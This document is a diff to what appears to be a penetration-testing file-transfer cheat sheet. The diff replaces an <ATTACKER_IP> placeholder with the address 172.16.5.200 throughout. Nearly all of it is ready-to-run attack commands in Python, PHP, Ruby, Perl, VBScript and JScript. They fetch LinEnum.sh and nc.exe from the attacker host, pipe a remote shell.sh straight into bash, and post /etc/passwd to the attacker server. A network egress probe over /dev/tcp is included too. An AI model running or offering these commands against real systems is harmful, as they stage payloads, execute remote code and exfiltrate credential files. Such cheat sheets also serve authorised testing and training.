@@ -34,7 +34,7 @@ where cscript.exe mshta.exe powershell.exe
 ### Network Egress Testing
 ```bash
 # Test outbound connectivity to attacker server
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/8000' && echo "Port 8000 OPEN"
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/8000' && echo "Port 8000 OPEN"
 ```
 
 ### Language Capability Check
@@ -105,13 +105,13 @@ php -r "var_dump(ini_get('allow_url_fopen'));"
 ### DOWNLOAD
 ```bash
 # Python 3 (Standard Library - Most Reliable)
-python3 -c 'import urllib.request; urllib.request.urlretrieve("http://<ATTACKER_IP>:8000/LinEnum.sh", "LinEnum.sh")'
+python3 -c 'import urllib.request; urllib.request.urlretrieve("http://172.16.5.200:8000/LinEnum.sh", "LinEnum.sh")'
 
 # Python 3 (With Custom User-Agent)
-python3 -c 'import urllib.request; req=urllib.request.Request("http://<ATTACKER_IP>:8000/file.txt", headers={"User-Agent": "Mozilla/5.0"}); urllib.request.urlretrieve(req, "file.txt")'
+python3 -c 'import urllib.request; req=urllib.request.Request("http://172.16.5.200:8000/file.txt", headers={"User-Agent": "Mozilla/5.0"}); urllib.request.urlretrieve(req, "file.txt")'
 
 # Python 2 (Legacy Systems)
-python2.7 -c 'import urllib; urllib.urlretrieve("http://<ATTACKER_IP>:8000/LinEnum.sh", "LinEnum.sh")'
+python2.7 -c 'import urllib; urllib.urlretrieve("http://172.16.5.200:8000/LinEnum.sh", "LinEnum.sh")'
 ```
 
 ### UPLOAD
@@ -120,7 +120,7 @@ python2.7 -c 'import urllib; urllib.urlretrieve("http://<ATTACKER_IP>:8000/LinEn
 python3 -c '
 import http.client, urllib.parse
 with open("/etc/passwd", "rb") as f: data = f.read()
-conn = http.client.HTTPConnection("<ATTACKER_IP>", 8000)
+conn = http.client.HTTPConnection("172.16.5.200", 8000)
 conn.request("POST", "/upload", body=data, headers={"Content-Type": "application/octet-stream"})
 print(conn.getresponse().read())
 '
@@ -136,13 +136,13 @@ print(conn.getresponse().read())
 ### DOWNLOAD
 ```bash
 # PHP (Simple file_get_contents)
-php -r 'file_put_contents("LinEnum.sh", file_get_contents("http://<ATTACKER_IP>:8000/LinEnum.sh"));'
+php -r 'file_put_contents("LinEnum.sh", file_get_contents("http://172.16.5.200:8000/LinEnum.sh"));'
 
 # PHP (Streaming for larger files)
-php -r '$rem = fopen("http://<ATTACKER_IP>:8000/file.bin", "rb"); $loc = fopen("file.bin", "wb"); while ($buf = fread($rem, 1024)) { fwrite($loc, $buf); } fclose($loc); fclose($rem);'
+php -r '$rem = fopen("http://172.16.5.200:8000/file.bin", "rb"); $loc = fopen("file.bin", "wb"); while ($buf = fread($rem, 1024)) { fwrite($loc, $buf); } fclose($loc); fclose($rem);'
 
 # PHP (Fileless Execution via Pipe)
-php -r 'echo file_get_contents("http://<ATTACKER_IP>:8000/shell.sh");' | bash
+php -r 'echo file_get_contents("http://172.16.5.200:8000/shell.sh");' | bash
 ```
 
 ---
@@ -155,19 +155,19 @@ php -r 'echo file_get_contents("http://<ATTACKER_IP>:8000/shell.sh");' | bash
 ### RUBY
 ```bash
 # Download
-ruby -e 'require "net/http"; File.write("LinEnum.sh", Net::HTTP.get(URI.parse("http://<ATTACKER_IP>:8000/LinEnum.sh")))'
+ruby -e 'require "net/http"; File.write("LinEnum.sh", Net::HTTP.get(URI.parse("http://172.16.5.200:8000/LinEnum.sh")))'
 
 # Upload
-ruby -e 'require "net/http"; File.open("/etc/passwd") {|f| Net::HTTP.post(URI("http://<ATTACKER_IP>:8000/upload"), f.read)}'
+ruby -e 'require "net/http"; File.open("/etc/passwd") {|f| Net::HTTP.post(URI("http://172.16.5.200:8000/upload"), f.read)}'
 ```
 
 ### PERL
 ```bash
 # Download (LWP::Simple)
-perl -e 'use LWP::Simple; getstore("http://<ATTACKER_IP>:8000/LinEnum.sh", "LinEnum.sh");'
+perl -e 'use LWP::Simple; getstore("http://172.16.5.200:8000/LinEnum.sh", "LinEnum.sh");'
 
 # Download (File::Fetch)
-perl -e 'use File::Fetch; my $ff = File::Fetch->new(uri => "http://<ATTACKER_IP>:8000/file.txt"); $ff->fetch() or die $ff->error;'
+perl -e 'use File::Fetch; my $ff = File::Fetch->new(uri => "http://172.16.5.200:8000/file.txt"); $ff->fetch() or die $ff->error;'
 ```
 
 ---
@@ -187,7 +187,7 @@ echo xHttp.Send >> wget.vbs
 echo with bStrm: .type = 1: .open: .write xHttp.responseBody: .savetofile WScript.Arguments.Item(1), 2: end with >> wget.vbs
 
 :: 2. Execute via cscript
-cscript.exe /nologo wget.vbs http://<ATTACKER_IP>:8000/nc.exe C:\Users\Public\nc.exe
+cscript.exe /nologo wget.vbs http://172.16.5.200:8000/nc.exe C:\Users\Public\nc.exe
 ```
 
 ### DOWNLOAD (JScript)
@@ -199,7 +199,7 @@ echo var BinStream = new ActiveXObject("ADODB.Stream"); BinStream.Type = 1; BinS
 echo BinStream.Write(WinHttpReq.ResponseBody); BinStream.SaveToFile(WScript.Arguments(1)); >> wget.js
 
 :: 2. Execute via cscript
-cscript.exe /nologo wget.js http://<ATTACKER_IP>:8000/nc.exe C:\Users\Public\nc.exe
+cscript.exe /nologo wget.js http://172.16.5.200:8000/nc.exe C:\Users\Public\nc.exe
 ```
 
 ---
@@ -212,7 +212,7 @@ cscript.exe /nologo wget.js http://<ATTACKER_IP>:8000/nc.exe C:\Users\Public\nc.
 ### MULTI-LANGUAGE FALLBACK (Linux)
 ```bash
 #!/bin/bash
-URL="http://<ATTACKER_IP>:8000/LinEnum.sh"
+URL="http://172.16.5.200:8000/LinEnum.sh"
 OUT="LinEnum.sh"
 
 if command -v python3 >/dev/null 2>&1; then
